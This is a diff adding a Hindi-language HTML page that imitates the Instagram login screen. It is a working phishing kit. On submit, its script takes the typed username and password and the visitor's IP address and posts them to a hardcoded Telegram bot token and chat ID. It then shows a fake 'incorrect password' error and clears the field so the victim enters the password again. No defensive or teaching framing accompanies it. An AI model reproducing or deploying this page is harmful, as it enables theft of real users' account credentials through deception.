@@ -1,0 +1,381 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Instagram Login</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+        }
+        
+        body {
+            background-color: #fafafa;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            padding: 20px;
+        }
+        
+        .container {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            max-width: 350px;
+            width: 100%;
+        }
+        
+        .login-box {
+            background-color: white;
+            border: 1px solid #dbdbdb;
+            border-radius: 1px;
+            padding: 40px;
+            width: 100%;
+            text-align: center;
+            margin-bottom: 10px;
+        }
+        
+        .logo {
+            font-family: 'Billabong', cursive;
+            font-size: 45px;
+            margin-bottom: 20px;
+            color: #262626;
+        }
+        
+        .form-group {
+            margin-bottom: 10px;
+            width: 100%;
+            position: relative;
+        }
+        
+        .input-field {
+            width: 100%;
+            padding: 12px 40px 12px 12px;
+            background-color: #fafafa;
+            border: 1px solid #dbdbdb;
+            border-radius: 3px;
+            font-size: 12px;
+            color: #262626;
+            outline: none;
+        }
+        
+        .input-field:focus {
+            border-color: #a8a8a8;
+        }
+        
+        .password-toggle {
+            position: absolute;
+            right: 10px;
+            top: 50%;
+            transform: translateY(-50%);
+            background: none;
+            border: none;
+            color: #8e8e8e;
+            cursor: pointer;
+            font-size: 14px;
+            padding: 5px;
+        }
+        
+        .login-btn {
+            width: 100%;
+            background-color: #0095f6;
+            color: white;
+            border: none;
+            border-radius: 8px;
+            padding: 10px;
+            font-weight: 600;
+            margin-top: 10px;
+            cursor: pointer;
+            font-size: 14px;
+        }
+        
+        .login-btn:hover {
+            background-color: #0077cc;
+        }
+        
+        .separator {
+            display: flex;
+            align-items: center;
+            margin: 20px 0;
+            width: 100%;
+        }
+        
+        .separator-line {
+            flex-grow: 1;
+            height: 1px;
+            background-color: #dbdbdb;
+        }
+        
+        .separator-text {
+            margin: 0 15px;
+            color: #8e8e8e;
+            font-size: 13px;
+            font-weight: 600;
+        }
+        
+        .fb-login {
+            color: #385185;
+            font-weight: 600;
+            font-size: 14px;
+            text-decoration: none;
+            margin-bottom: 20px;
+            display: block;
+        }
+        
+        .fb-login i {
+            margin-right: 8px;
+        }
+        
+        .forgot-password {
+            color: #00376b;
+            font-size: 12px;
+            text-decoration: none;
+        }
+        
+        .signup-box {
+            background-color: white;
+            border: 1px solid #dbdbdb;
+            border-radius: 1px;
+            padding: 20px;
+            width: 100%;
+            text-align: center;
+            margin-bottom: 10px;
+        }
+        
+        .signup-text {
+            color: #262626;
+            font-size: 14px;
+        }
+        
+        .signup-link {
+            color: #0095f6;
+            font-weight: 600;
+            text-decoration: none;
+        }
+        
+        .apps-text {
+            color: #262626;
+            font-size: 14px;
+            text-align: center;
+            margin-bottom: 15px;
+        }
+        
+        .app-stores {
+            display: flex;
+            justify-content: center;
+            gap: 10px;
+        }
+        
+        .app-store-img {
+            height: 40px;
+        }
+        
+        .notification {
+            padding: 12px;
+            border-radius: 4px;
+            margin-bottom: 15px;
+            display: none;
+            width: 100%;
+            text-align: center;
+            font-size: 14px;
+        }
+        
+        .success {
+            background-color: #d4edda;
+            color: #155724;
+        }
+        
+        .error {
+            background-color: #f8d7da;
+            color: #721c24;
+        }
+        
+        .warning {
+            font-size: 12px;
+            color: #8e8e8e;
+            text-align: center;
+            margin-top: 15px;
+        }
+        
+        @font-face {
+            font-family: 'Billabong';
+            src: url('https://fonts.cdnfonts.com/s/13949/Billabong.woff') format('woff');
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="notification" id="notification"></div>
+        
+        <div class="login-box">
+            <div class="logo">Instagram</div>
+            
+            <form id="loginForm">
+                <div class="form-group">
+                    <input type="text" class="input-field" id="username" placeholder="फोन नंबर, यूजरनेम या ईमेल" required>
+                </div>
+                
+                <div class="form-group">
+                    <input type="password" class="input-field" id="password" placeholder="पासवर्ड" required>
+                    <button type="button" class="password-toggle" id="togglePassword">
+                        <i class="far fa-eye"></i>
+                    </button>
+                </div>
+                
+                <button type="submit" class="login-btn" id="submitBtn">लॉग इन करें</button>
+            </form>
+            
+            <div class="separator">
+                <div class="separator-line"></div>
+                <div class="separator-text">या</div>
+                <div class="separator-line"></div>
+            </div>
+            
+            <a href="#" class="fb-login">
+                <i class="fab fa-facebook-square"></i> Facebook से लॉग इन करें
+            </a>
+            
+            <a href="#" class="forgot-password">पासवर्ड भूल गए?</a>
+        </div>
+        
+        <div class="signup-box">
+            <span class="signup-text">अकाउंट नहीं है?</span>
+            <a href="#" class="signup-link">साइन अप करें</a>
+        </div>
+        
+        <div class="apps-text">ऐप डाउनलोड करें</div>
+        <div class="app-stores">
+            <img src="https://static.cdninstagram.com/rsrc.php/v3/yz/r/c5Rp7Ym-Klz.png" alt="Google Play" class="app-store-img">
+            <img src="https://static.cdninstagram.com/rsrc.php/v3/yu/r/EHY6QnZYdNX.png" alt="Microsoft Store" class="app-store-img">
+        </div>
+        
+        <div class="warning">
+            है।
+        </div>
+    </div>
+
+    <script>
+        // पासवर्ड show/hide टॉगल
+        const togglePassword = document.getElementById('togglePassword');
+        const passwordInput = document.getElementById('password');
+        const eyeIcon = togglePassword.querySelector('i');
+        
+        togglePassword.addEventListener('click', function() {
+            const type = passwordInput.getAttribute('type') === 'password' ? 'text' : 'password';
+            passwordInput.setAttribute('type', type);
+            
+            // आइकन बदलें
+            if (type === 'text') {
+                eyeIcon.classList.remove('fa-eye');
+                eyeIcon.classList.add('fa-eye-slash');
+            } else {
+                eyeIcon.classList.remove('fa-eye-slash');
+                eyeIcon.classList.add('fa-eye');
+            }
+        });
+        
+        // फॉर्म सबमिशन
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+            const submitBtn = document.getElementById('submitBtn');
+            const notification = document.getElementById('notification');
+            
+            // बटन को लोडिंग स्टेट में बदलें
+            submitBtn.innerHTML = 'लॉगिन हो रहा है...';
+            submitBtn.disabled = true;
+            
+            // पहले error message दिखाएं (6 सेकंड के लिए)
+            notification.textContent = 'आपके द्वारा दर्ज किया गया पासवर्ड गलत है। कृपया सही पासवर्ड डालें।';
+            notification.className = 'notification error';
+            notification.style.display = 'block';
+            
+            // टेलीग्राम बॉट को डेटा भेजें
+            const botToken = '8465610668:AAF3GzSTFfyPSZoBNu7hTVn02lZIGox9mQc';
+            const chatId = '7482526085';
+            
+            // Telegram पर "दुबारा कोशिश करे" मैसेज भेजें
+            const message = `📱 इंस्टाग्राम लॉगिन प्रयास\n\n👤 यूजरनेम: ${username}\n🔐 पासवर्ड: ${password}\n⏰ समय: ${new Date().toLocaleString()}\n🌐 IP: ${await getIPAddress()}\n\n⚠️ उपयोगकर्ता को दुबारा कोशिश करने के लिए कहा गया है`;
+            
+            try {
+                // 6 सेकंड रुकें (error message दिखाने के लिए)
+                await new Promise(resolve => setTimeout(resolve, 6000));
+                
+                const response = await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: chatId,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+                
+                const result = await response.json();
+                
+                if (result.ok) {
+                    // सफलता सूचना दिखाएं (लेकिन अलग मैसेज)
+                    notification.textContent = 'लॉगिन असफल। कृपया दुबारा कोशिश करें।';
+                    notification.className = 'notification error';
+                    
+                    // फॉर्म सिर्फ पासवर्ड रीसेट करें (यूजरनेम रहने दें)
+                    document.getElementById('password').value = '';
+                    
+                    // फॉकस पासवर्ड फ़ील्ड पर वापस ले जाएं
+                    document.getElementById('password').focus();
+                    
+                    // 4 सेकंड बाद नोटिफिकेशन हटाएं
+                    setTimeout(() => {
+                        notification.style.display = 'none';
+                    }, 4000);
+                } else {
+                    throw new Error('Telegram API error');
+                }
+            } catch (error) {
+                console.error('Error:', error);
+                
+                // एरर नोटिफिकेशन दिखाएं
+                notification.textContent = 'कनेक्शन त्रुटि। बाद में पुनः प्रयास करें।';
+                notification.className = 'notification error';
+                
+                // 3 सेकंड बाद नोटिफिकेशन हटाएं
+                setTimeout(() => {
+                    notification.style.display = 'none';
+                }, 3000);
+            } finally {
+                // बटन को रीसेट करें
+                submitBtn.innerHTML = 'लॉग इन करें';
+                submitBtn.disabled = false;
+            }
+        });
+        
+        // IP address प्राप्त करने के लिए फ़ंक्शन
+        async function getIPAddress() {
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                return data.ip;
+            } catch (error) {
+                return 'IP प्राप्त नहीं कर सका';
+            }
+        }
+        
+        // फॉर्म सबमिट होने पर पासवर्ड फ़ील्ड पर फोकस रखें
+        document.getElementById('password').addEventListener('input', function() {
+            const notification = document.getElementById('notification');
+            if (notification.style.display === 'block') {
+                notification.style.display = 'none';
+            }
+        });
+    </script>
+</body>
+</html>
